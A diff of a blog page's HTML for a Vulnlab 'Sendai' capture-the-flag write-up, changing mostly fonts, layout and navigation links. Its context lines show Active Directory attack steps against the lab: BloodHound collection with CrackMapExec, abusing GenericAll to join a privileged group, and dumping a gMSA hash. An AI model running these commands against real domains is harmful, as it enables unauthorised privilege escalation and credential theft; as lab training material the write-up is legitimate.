@@ -44,8 +44,7 @@
       var a = s || d.getAttribute('data-appearance');
       var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
       var v = null;
-      try { v = localStorage.getItem('morpho-view'); } catch (e) {}
-      if (v === 'grid' || v === 'list') d.setAttribute('data-view', v);
+      
       d.setAttribute('data-appearance', a);
       d.setAttribute('data-theme', dark ? 'dark' : 'light');
       if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
@@ -53,6 +52,7 @@
     })();
   </script>
   <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/ibm-plex-sans-latin.woff2">
   
 <link rel="stylesheet" href="/css/morpho.css">
 
@@ -60,6 +60,7 @@
     :root { --accent: #2547d0; }
     [data-theme="dark"] { --accent: #7d95ff; }
     
+    :root { --font-prose: "IBM Plex Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
     @view-transition { navigation: auto; }
   </style>
   <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
@@ -70,7 +71,7 @@
 
 <meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
 
-<body class="is-post">
+<body class="is-post body-plex">
   <a class="skip-link" href="#main">Skip to content</a>
   <header class="site-header" data-header>
   <div class="header-inner">
@@ -139,7 +140,7 @@
     
     
 <article class="post" style="--h: 227">
-  <header class="post-head has-cover">
+  <header class="post-head">
     <div class="post-wash" aria-hidden="true"></div>
     <div class="wrap post-head-inner">
       
@@ -148,7 +149,7 @@
         </nav>
       
       <h1 class="post-title">Sendai - Vulnlab</h1>
-      <p class="post-lede">Expired password reset, GenericAll, gMSA password, ADCS ESC4</p>
+      
       
 <ul class="post-meta">
   <li><time datetime="2024-03-17T17:13:40.000Z">Mar 17, 2024</time></li>
@@ -157,8 +158,6 @@
   <li class="meta-words">631 words</li>
 </ul>
 
-      
-        <figure class="post-cover"><img src="/img/thumbnails/sendai-vulnlab-cat.svg" alt="" fetchpriority="high"></figure>
       
     </div>
   </header>
@@ -192,7 +191,7 @@
 <figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cat .sqlconfig</span><br><span class="line is-out">Server=dc.sendai.vl,1433;Database=prod;User Id=sqlsvc;Password=&lt;REDACTED&gt;;</span><br></pre></td></tr></table></div></figure>
 <h2 id="GenericALL"><a href="#GenericALL" class="headerlink" title="GenericALL"></a>GenericALL</h2><p>Let’s use bloodhound to get a better view of the network and what permissions our user has. I prefer to use BloodHound from CrackMapExec since it was integrated</p>
 <figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme ldap sendai.vl -u &#x27;Elliot.Yates&#x27; -p &#x27;Passw0rd@&#x27; --bloodhound -ns 10.10.79.192 -c all</span><br></pre></td></tr></table></div></figure>
-<p>From BloodHound we can see that our user Elliot is a member of the Support group, which has GenericAll privileges to the OU <a href="mailto:&#65;&#x44;&#77;&#83;&#86;&#x43;&#x40;&#83;&#x45;&#x4e;&#x44;&#x41;&#x49;&#x2e;&#86;&#76;">&#65;&#x44;&#77;&#83;&#86;&#x43;&#x40;&#83;&#x45;&#x4e;&#x44;&#x41;&#x49;&#x2e;&#86;&#76;</a>. So We can simply add our user to the ADMSVC group</p>
+<p>From BloodHound we can see that our user Elliot is a member of the Support group, which has GenericAll privileges to the OU <a href="mailto:&#65;&#68;&#x4d;&#x53;&#x56;&#x43;&#64;&#83;&#69;&#x4e;&#68;&#65;&#73;&#x2e;&#86;&#76;">&#65;&#68;&#x4d;&#x53;&#x56;&#x43;&#64;&#83;&#69;&#x4e;&#68;&#65;&#73;&#x2e;&#86;&#76;</a>. So We can simply add our user to the ADMSVC group</p>
 <figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>net rpc group addmem &quot;ADMSVC&quot; Elliot.Yates -U sendai.vl/Elliot.Yates -S sendai.vl</span><br><span class="line is-out">Password for [SENDAI.VL\Elliot.Yates]:</span><br></pre></td></tr></table></div></figure>
 <h2 id="gMSA-Password"><a href="#gMSA-Password" class="headerlink" title="gMSA Password"></a>gMSA Password</h2><p>Now that we are a member of the <code class="nb">ADMSVC</code> group, we can retrieve the password for the GMSA MGTSVC, since MGTSVC is a Group Managed Service Account (the path is shown in BloodHound).<br>To do this, let’s use the <code class="nb">--gmsa</code> option in CrackMapExec</p>
 <figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme ldap sendai.vl -u Elliot.Yates -p Passw0rd@ --gmsa</span><br><span class="line is-out">SMB         10.10.79.192    445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">LDAP        10.10.79.192    636    DC               [+] sendai.vl\Elliot.Yates:Passw0rd@</span><br><span class="line is-out">LDAP        10.10.79.192    636    DC               [*] Getting GMSA Passwords</span><br><span class="line is-out">LDAP        10.10.79.192    636    DC               Account: mgtsvc$              NTLM: &lt;REDACTED&gt;</span><br></pre></td></tr></table></div></figure>
@@ -231,28 +230,20 @@
         
 
         
-          <section class="license">
-            <div class="license-row"><span>Author</span><strong>serioton</strong></div>
-            <div class="license-row"><span>Link</span>
-              <a class="license-link" href="https://seriotonctf.github.io/Sendai-Vulnlab/">https://seriotonctf.github.io/Sendai-Vulnlab/</a>
-              <button type="button" class="mini-btn" aria-label="Copy link" data-copy-text="https://seriotonctf.github.io/Sendai-Vulnlab/" data-done="Copied"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><rect width="14" height="14" x="8" y="8" rx="2" ry="2" /><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2" /></svg><span>Copy link</span></button>
-            </div>
-            <div class="license-row"><span>License</span><p>Shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a> unless noted otherwise.</p></div>
-          </section>
-        
 
         
           <nav class="adjacent" aria-label="More posts">
             
-              <a class="adjacent-link" href="/Escape-Vulnlab/" rel="prev" style="--h: 174">
-                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Newer</span>
-                <span class="adjacent-title">Escape - Vulnlab</span>
+            
+              <a class="adjacent-link" href="/CrackMapExec-and-NetExec-Cheat-Sheet/" rel="prev" style="--h: 268">
+                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Older</span>
+                <span class="adjacent-title">NetExec Cheatsheet</span>
               </a>
             
             
-              <a class="adjacent-link is-next" href="/CrackMapExec-and-NetExec-Cheat-Sheet/" rel="next" style="--h: 268">
-                <span class="adjacent-dir">Older <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
-                <span class="adjacent-title">NetExec Cheatsheet</span>
+              <a class="adjacent-link is-next" href="/Escape-Vulnlab/" rel="next" style="--h: 174">
+                <span class="adjacent-dir">Newer <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
+                <span class="adjacent-title">Escape - Vulnlab</span>
               </a>
             
           </nav>
@@ -352,7 +343,7 @@
 
       <p>&copy; 2023–2026 serioton</p>
     </div>
-    
+    <p class="footer-text">Posts are shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a></p>
   </div>
 </footer>
 <button class="to-top" type="button" data-to-top aria-label="Back to top">
